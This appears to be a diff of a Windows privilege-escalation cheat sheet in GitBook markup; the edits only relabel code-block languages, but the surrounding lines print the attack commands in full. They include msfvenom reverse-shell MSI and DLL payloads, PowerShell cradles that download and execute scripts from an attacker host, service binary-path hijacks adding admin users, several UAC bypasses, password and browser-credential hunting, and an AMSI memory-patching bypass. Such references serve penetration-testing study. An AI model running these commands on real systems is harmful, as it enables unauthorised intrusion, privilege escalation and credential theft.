@@ -49,7 +49,7 @@ net localgroup administrators
 {% endcode %}
 
 {% code title="Enumerate services — look for unquoted paths and weak permissions" overflow="wrap" %}
-```text
+```batch
 wmic service get name,displayname,pathname,startmode
 sc qc <service_name>
 ```
@@ -62,21 +62,21 @@ schtasks /query /fo LIST /v | findstr /i "task name\|run as\|status"
 {% endcode %}
 
 {% code title="Enumerate autorun registry keys" overflow="wrap" %}
-```text
+```batch
 reg query HKLM\SOFTWARE\Microsoft\Windows\CurrentVersion\Run
 reg query HKCU\SOFTWARE\Microsoft\Windows\CurrentVersion\Run
 ```
 {% endcode %}
 
 {% code title="Search registry for password strings" overflow="wrap" %}
-```text
+```batch
 reg query HKLM /f password /t REG_SZ /s
 reg query HKCU /f password /t REG_SZ /s
 ```
 {% endcode %}
 
 {% code title="Installed software — check for vulnerable versions" overflow="wrap" %}
-```text
+```batch
 wmic product get name,version,vendor | sort
 ```
 {% endcode %}
@@ -88,7 +88,7 @@ ipconfig /all && route print && arp -a
 {% endcode %}
 
 {% code title="Listening ports — check for internal services" overflow="wrap" %}
-```text
+```bash
 netstat -ano | findstr LISTENING
 ```
 {% endcode %}
@@ -101,7 +101,7 @@ dir /s /b *pass* *cred* *vnc* *.config 2>nul
 {% endcode %}
 
 {% code title="PowerShell credential file search" overflow="wrap" %}
-```text
+```powershell
 PowerShell: Get-ChildItem -Path C:\ -Include *.txt,*.xml,*.config -Recurse -ErrorAction SilentlyContinue | Select-String -Pattern "password|passwd|credential" 2>$null
 ```
 {% endcode %}
@@ -120,7 +120,7 @@ accesschk.exe -uwdqs "Everyone" C:\ 2>nul
 <summary>AlwaysInstallElevated</summary>
 
 {% code title="Check if AlwaysInstallElevated is enabled (both HKCU and HKLM must be 1)" overflow="wrap" %}
-```text
+```batch
 reg query HKCU\SOFTWARE\Policies\Microsoft\Windows\Installer /v AlwaysInstallElevated
 reg query HKLM\SOFTWARE\Policies\Microsoft\Windows\Installer /v AlwaysInstallElevated
 # Both must be 0x1 for exploitation
@@ -128,7 +128,7 @@ reg query HKLM\SOFTWARE\Policies\Microsoft\Windows\Installer /v AlwaysInstallEle
 {% endcode %}
 
 {% code title="Generate and install malicious MSI with SYSTEM privileges" overflow="wrap" %}
-```text
+```bash
 # Generate malicious MSI (Linux/Windows):
 msfvenom -p windows/x64/shell_reverse_tcp LHOST=<IP> LPORT=4444 -f msi -o evil.msi
 
@@ -138,7 +138,7 @@ msiexec /quiet /qn /i evil.msi
 {% endcode %}
 
 {% code title="Download and execute MSI via PowerShell" overflow="wrap" %}
-```text
+```powershell
 # PowerShell PrivEsc via AlwaysInstallElevated:
 $msi = "C:\Windows\Temp\evil.msi"
 Invoke-WebRequest -Uri "http://<IP>/evil.msi" -OutFile $msi
@@ -153,7 +153,7 @@ Start-Process msiexec.exe -ArgumentList "/quiet /qn /i $msi" -Wait
 <summary>Unquoted Service Paths</summary>
 
 {% code title="Find unquoted service paths with spaces — each space is a potential insertion point" overflow="wrap" %}
-```text
+```batch
 wmic service get name,displayname,pathname,startmode | findstr /i "auto" | findstr /i /v "C:\Windows\\" | findstr /i /v """
 
 # Look for paths like:
@@ -174,7 +174,7 @@ sc start VulnerableService
 {% endcode %}
 
 {% code title="PowerShell method to enumerate unquoted auto-start services" overflow="wrap" %}
-```text
+```powershell
 # PowerShell one-liner to find unquoted service paths:
 Get-WmiObject -Class win32_service | Where-Object {$_.PathName -notmatch '"' -and $_.PathName -match ' ' -and $_.StartMode -eq "Auto"} | Select Name, PathName
 ```
@@ -196,7 +196,7 @@ accesschk.exe -uwcqv <username> *
 {% endcode %}
 
 {% code title="Change service binary path to malicious command or executable" overflow="wrap" %}
-```text
+```batch
 # If SERVICE_CHANGE_CONFIG on a service:
 sc config <ServiceName> binpath= "cmd.exe /k net localgroup Administrators <username> /add"
 sc stop <ServiceName>
@@ -257,14 +257,14 @@ BOOL APIENTRY DllMain(HMODULE hModule, DWORD reason, LPVOID lpReserved) {
 {% endcode %}
 
 {% code title="Generate reverse shell DLL payload with msfvenom" overflow="wrap" %}
-```text
+```bash
 # Using msfvenom:
 msfvenom -p windows/x64/shell_reverse_tcp LHOST=<IP> LPORT=4444 -f dll -o evil.dll
 ```
 {% endcode %}
 
 {% code title="Find writable directories in PATH for DLL planting" overflow="wrap" %}
-```text
+```bash
 # Check PATH directories for writable locations:
 echo %PATH%
 icacls "C:\some\path\in\PATH"
@@ -279,7 +279,7 @@ icacls "C:\some\path\in\PATH"
 <summary>Token Impersonation</summary>
 
 {% code title="Check for SeImpersonatePrivilege — common in web service contexts" overflow="wrap" %}
-```text
+```batch
 # Check current privileges:
 whoami /priv
 # Look for: SeImpersonatePrivilege, SeAssignPrimaryTokenPrivilege
@@ -325,7 +325,7 @@ whoami /priv
 <summary>UAC Bypass</summary>
 
 {% code title="Enumerate UAC configuration level" overflow="wrap" %}
-```text
+```batch
 # Check UAC level:
 reg query HKLM\SOFTWARE\Microsoft\Windows\CurrentVersion\Policies\System
 # ConsentPromptBehaviorAdmin = 5 → UAC enabled
@@ -334,7 +334,7 @@ reg query HKLM\SOFTWARE\Microsoft\Windows\CurrentVersion\Policies\System
 {% endcode %}
 
 {% code title="fodhelper.exe UAC bypass — auto-elevated binary that reads HKCU registry" overflow="wrap" %}
-```text
+```batch
 # fodhelper.exe bypass (Windows 10):
 reg add HKCU\Software\Classes\ms-settings\Shell\Open\command /d "cmd.exe" /f
 reg add HKCU\Software\Classes\ms-settings\Shell\Open\command /v "DelegateExecute" /f
@@ -345,7 +345,7 @@ reg delete HKCU\Software\Classes\ms-settings /f
 {% endcode %}
 
 {% code title="eventvwr.exe UAC bypass via HKCU hijacking" overflow="wrap" %}
-```text
+```batch
 # eventvwr.exe bypass (Windows 7-10):
 reg add HKCU\Software\Classes\mscfile\shell\open\command /d "cmd.exe" /f
 reg add HKCU\Software\Classes\mscfile\shell\open\command /v "DelegateExecute" /f
@@ -355,7 +355,7 @@ reg delete HKCU\Software\Classes\mscfile /f
 {% endcode %}
 
 {% code title="sdclt.exe UAC bypass via App Paths hijacking" overflow="wrap" %}
-```text
+```batch
 # sdclt.exe bypass (Windows 10):
 reg add HKCU\Software\Microsoft\Windows\CurrentVersion\App Paths\control.exe /d "cmd.exe" /f
 sdclt.exe
@@ -419,7 +419,7 @@ vaultcmd /listcreds:"Windows Credentials"
 {% endcode %}
 
 {% code title="Find cleartext credentials in Windows deployment files" overflow="wrap" %}
-```text
+```batch
 # Search for unattend.xml, sysprep.inf credentials:
 dir /s /b C:\*.xml C:\*.ini 2>nul | findstr /i "unattend sysprep"
 findstr /si password C:\Windows\Panther\unattend.xml
@@ -428,7 +428,7 @@ findstr /si password C:\Windows\system32\sysprep.inf
 {% endcode %}
 
 {% code title="Locate Chrome credential database for offline extraction" overflow="wrap" %}
-```text
+```powershell
 # Browser credential extraction (Chrome):
 PowerShell: Get-ChildItem -Path "C:\Users\*\AppData\Local\Google\Chrome\User Data\Default\Login Data" -ErrorAction SilentlyContinue
 ```
@@ -441,7 +441,7 @@ PowerShell: Get-ChildItem -Path "C:\Users\*\AppData\Local\Google\Chrome\User Dat
 <summary>PowerShell Bypass</summary>
 
 {% code title="PowerShell execution policy bypass flags" overflow="wrap" %}
-```text
+```powershell
 # Execution policy bypass:
 powershell -ExecutionPolicy Bypass -File script.ps1
 powershell -ep bypass -enc <base64>
@@ -458,7 +458,7 @@ PowerShell.exe -nop -noni -w hidden -c "IEX (iwr http://<IP>/payload.ps1)"
 {% endcode %}
 
 {% code title="AMSI memory context corruption bypass" overflow="wrap" %}
-```text
+```powershell
 # AMSI bypass via memory patching (2023+):
 $a=[Ref].Assembly.GetType('System.Management.Automation.AmsiUtils')
 $b=$a.GetField('amsiContext',[Reflection.BindingFlags]'NonPublic,Static')
@@ -478,7 +478,7 @@ powershell -version 2 -c "whoami"
 {% endcode %}
 
 {% code title="PowerShell and LOLBIN download cradles for file retrieval" overflow="wrap" %}
-```text
+```powershell
 # Download cradle variants:
 IEX(New-Object Net.WebClient).DownloadString("http://<IP>/ps.ps1")
 IEX(Invoke-RestMethod "http://<IP>/ps.ps1")
